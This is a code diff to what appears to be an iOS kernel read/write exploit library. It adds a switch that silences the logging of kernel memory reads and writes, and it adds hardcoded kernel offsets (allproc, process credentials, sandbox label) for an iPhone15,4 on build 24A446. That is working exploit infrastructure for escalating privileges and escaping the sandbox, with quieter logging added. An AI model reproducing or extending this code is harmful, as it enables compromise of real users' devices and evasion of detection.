@@ -322,9 +322,11 @@ int krw_kreadbuf(uint64_t address, void *output, size_t size) {
                     socketError.localizedDescription ?: @"socket read failed");
             }
             gLastError = @"";
-            [gContext recordAPIEvent:[NSString stringWithFormat:
-                @"KRW_API kreadbuf PASS address=%@ size=0x%zx route=socket ane_per_operation=0 elapsed_ms=%llu",
-                Hex64(address), size, ElapsedMilliseconds(start)]];
+            if (!gContext.isLoggingSuppressed) {
+                [gContext recordAPIEvent:[NSString stringWithFormat:
+                    @"KRW_API kreadbuf PASS address=%@ size=0x%zx route=socket ane_per_operation=0 elapsed_ms=%llu",
+                    Hex64(address), size, ElapsedMilliseconds(start)]];
+            }
             return KRWStatusOK;
         }
         if (!(gContext.capabilities & KRWCapabilityArbitraryMappedRead)) {
@@ -347,10 +349,12 @@ int krw_kreadbuf(uint64_t address, void *output, size_t size) {
                     error.localizedDescription ?: gContext.lastError]);
         }
         gLastError = @"";
-        [gContext recordAPIEvent:[NSString stringWithFormat:
-            @"KRW_API kreadbuf PASS address=%@ size=0x%zx route=%@ elapsed_ms=%llu",
-            Hex64(address), size, bulkRoute ? @"ack-cache" : @"sealed-read",
-            ElapsedMilliseconds(start)]];
+        if (!gContext.isLoggingSuppressed) {
+            [gContext recordAPIEvent:[NSString stringWithFormat:
+                @"KRW_API kreadbuf PASS address=%@ size=0x%zx route=%@ elapsed_ms=%llu",
+                Hex64(address), size, bulkRoute ? @"ack-cache" : @"sealed-read",
+                ElapsedMilliseconds(start)]];
+        }
         return KRWStatusOK;
     } @finally {
         [lock unlock];
@@ -436,9 +440,11 @@ int krw_kmax64(uint64_t address, uint64_t value) {
                     error.localizedDescription ?: gContext.lastError]);
         }
         gLastError = @"";
-        [gContext recordAPIEvent:[NSString stringWithFormat:
-            @"KRW_API kmax64 PASS address=%@ value=%@ elapsed_ms=%llu",
-            Hex64(address), Hex64(value), ElapsedMilliseconds(start)]];
+        if (!gContext.isLoggingSuppressed) {
+            [gContext recordAPIEvent:[NSString stringWithFormat:
+                @"KRW_API kmax64 PASS address=%@ value=%@ elapsed_ms=%llu",
+                Hex64(address), Hex64(value), ElapsedMilliseconds(start)]];
+        }
         return KRWStatusOK;
     } @finally {
         [lock unlock];
@@ -468,9 +474,11 @@ int krw_kzero64(uint64_t address) {
                     error.localizedDescription ?: gContext.lastError]);
         }
         gLastError = @"";
-        [gContext recordAPIEvent:[NSString stringWithFormat:
-            @"KRW_API kzero64 PASS address=%@ elapsed_ms=%llu",
-            Hex64(address), ElapsedMilliseconds(start)]];
+        if (!gContext.isLoggingSuppressed) {
+            [gContext recordAPIEvent:[NSString stringWithFormat:
+                @"KRW_API kzero64 PASS address=%@ elapsed_ms=%llu",
+                Hex64(address), ElapsedMilliseconds(start)]];
+        }
         return KRWStatusOK;
     } @finally {
         [lock unlock];
@@ -500,9 +508,11 @@ int krw_kwrite64_exact(uint64_t address, uint64_t value) {
                     error.localizedDescription ?: gContext.lastError]);
         }
         gLastError = @"";
-        [gContext recordAPIEvent:[NSString stringWithFormat:
-            @"KRW_API kwrite64_exact PASS address=%@ value=%@ elapsed_ms=%llu",
-            Hex64(address), Hex64(value), ElapsedMilliseconds(start)]];
+        if (!gContext.isLoggingSuppressed) {
+            [gContext recordAPIEvent:[NSString stringWithFormat:
+                @"KRW_API kwrite64_exact PASS address=%@ value=%@ elapsed_ms=%llu",
+                Hex64(address), Hex64(value), ElapsedMilliseconds(start)]];
+        }
         return KRWStatusOK;
     } @finally {
         [lock unlock];
@@ -555,9 +565,11 @@ int krw_kwrite64_observed(uint64_t address, uint64_t value) {
                     error.localizedDescription ?: gContext.lastError]);
         }
         gLastError = @"";
-        [gContext recordAPIEvent:[NSString stringWithFormat:
-            @"KRW_API kwrite64_observed PASS address=%@ elapsed_ms=%llu",
-            Hex64(address), ElapsedMilliseconds(start)]];
+        if (!gContext.isLoggingSuppressed) {
+            [gContext recordAPIEvent:[NSString stringWithFormat:
+                @"KRW_API kwrite64_observed PASS address=%@ elapsed_ms=%llu",
+                Hex64(address), ElapsedMilliseconds(start)]];
+        }
         return KRWStatusOK;
     } @finally {
         [lock unlock];
@@ -583,9 +595,11 @@ int krw_kwritebuf(uint64_t address, const void *input, size_t size) {
                     socketError.localizedDescription ?: @"socket write failed");
             }
             gLastError = @"";
-            [gContext recordAPIEvent:[NSString stringWithFormat:
-                @"KRW_API kwritebuf PASS address=%@ size=0x%zx route=socket ane_per_operation=0 neighbors_restored=1 elapsed_ms=%llu",
-                Hex64(address), size, ElapsedMilliseconds(start)]];
+            if (!gContext.isLoggingSuppressed) {
+                [gContext recordAPIEvent:[NSString stringWithFormat:
+                    @"KRW_API kwritebuf PASS address=%@ size=0x%zx route=socket ane_per_operation=0 neighbors_restored=1 elapsed_ms=%llu",
+                    Hex64(address), size, ElapsedMilliseconds(start)]];
+            }
             return KRWStatusOK;
         }
         if (!(gContext.capabilities & KRWCapabilityArbitraryMappedWrite)) {
@@ -610,11 +624,13 @@ int krw_kwritebuf(uint64_t address, const void *input, size_t size) {
         gLastError = @"";
         BOOL transientZero =
             (gContext.capabilities & KRWCapabilityTransientZeroWrite) != 0;
-        [gContext recordAPIEvent:[NSString stringWithFormat:
-            @"KRW_API kwritebuf PASS address=%@ size=0x%zx route=%@ transient_zero=%d neighbors_restored=1 elapsed_ms=%llu",
-            Hex64(address), size,
-            bulkRoute ? @"observed-cache" : @"sealed-exact",
-            transientZero, ElapsedMilliseconds(start)]];
+        if (!gContext.isLoggingSuppressed) {
+            [gContext recordAPIEvent:[NSString stringWithFormat:
+                @"KRW_API kwritebuf PASS address=%@ size=0x%zx route=%@ transient_zero=%d neighbors_restored=1 elapsed_ms=%llu",
+                Hex64(address), size,
+                bulkRoute ? @"observed-cache" : @"sealed-exact",
+                transientZero, ElapsedMilliseconds(start)]];
+        }
         return KRWStatusOK;
     } @finally {
         [lock unlock];
@@ -628,12 +644,24 @@ BOOL krw_process_layout(KRWProcessLayout *layout) {
     if (sysctlbyname("hw.machine", machine, &size, NULL, 0) != 0) return NO;
     size = sizeof(build) - 1;
     if (sysctlbyname("kern.osversion", build, &size, NULL, 0) != 0) return NO;
+    memset(layout, 0, sizeof(*layout));
+    if (strcmp(build, "24A446") == 0 &&
+        strcmp(machine, "iPhone15,4") == 0) {
+        // A16 (iPhone15,4) / 24A446 exact layout from the release
+        // kernelcache; task is proc->p_proc_ro->pr_task.
+        layout->allproc = 0xfffffff00af58180ULL;
+        layout->procPidOffset = 0x60;
+        layout->procROOffset = 0x18;
+        layout->procROCredOffset = 0x30;
+        layout->credLabelOffset = 0x78;
+        layout->labelSandboxOffset = 0x10;
+        return YES;
+    }
     if (strcmp(build, "24B156") != 0) return NO;
     const BOOL isH18Pro = strcmp(machine, "iPhone18,1") == 0 ||
                           strcmp(machine, "iPhone18,2") == 0;
     const BOOL isAir = strcmp(machine, "iPhone18,4") == 0;
     if (!isH18Pro && !isAir) return NO;
-    memset(layout, 0, sizeof(*layout));
     // Exact 24B156 layout: iPhone18,1/iPhone18,2 share one allproc address;
     // iPhone Air (iPhone18,4, d23) has its own.
     layout->allproc = isAir ? 0xfffffe000b854940ULL
